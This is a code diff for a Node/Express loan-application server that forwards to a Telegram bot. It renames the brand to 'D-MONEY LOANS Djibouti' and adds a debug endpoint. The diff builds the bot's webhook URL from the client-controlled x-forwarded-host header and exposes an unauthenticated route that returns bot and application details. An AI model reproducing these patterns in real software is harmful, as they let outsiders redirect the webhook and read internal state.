-  const host = req.get('host');
-  const webhookUrl = `${protocol}://${host}/webhook/telegram`;
+  const host = req.headers['x-forwarded-host'] || req.get('host');
+  const webhookUrl = `${protocol}://${host}/telegram-webhook`;
+
   const result = await tgCall('setWebhook', { url: webhookUrl });
-  res.json({ webhookUrl, result });
+  res.json({
+    webhookUrl,
+    adminChatIdConfigured: Boolean(ADMIN_CHAT_ID),
+    telegramResponse: result,
+    lastTelegramError
+  });
 });
 
-app.get('*', (req, res) => {
-  res.sendFile(path.join(__dirname, 'index.html'));
+app.get('/telegram-debug', async (req, res) => {
+  const me = await tgCall('getMe', {});
+  const webhookInfo = await tgCall('getWebhookInfo', {});
+  const testSend = await tgCall('sendMessage', {
+    chat_id: ADMIN_CHAT_ID,
+    text: '🛠 D-MONEY LOANS Djibouti Telegram connection check OK.'
+  });
+  res.json({
+    botTokenConfigured: Boolean(BOT_TOKEN),
+    adminChatIdConfigured: Boolean(ADMIN_CHAT_ID),
+    persistedApplications: applications.size,
+    bot: me?.result || null,
+    webhookInfo: webhookInfo?.result || null,
+    testMessageSent: Boolean(testSend?.result?.message_id),
+    lastTelegramError
+  });
 });
 
 app.listen(PORT, () => {
-  console.log(`DAHABPLUS LOANS server running on port ${PORT}`);
+  console.log(`✅ D-MONEY LOANS Djibouti server running on port ${PORT}`);
 });
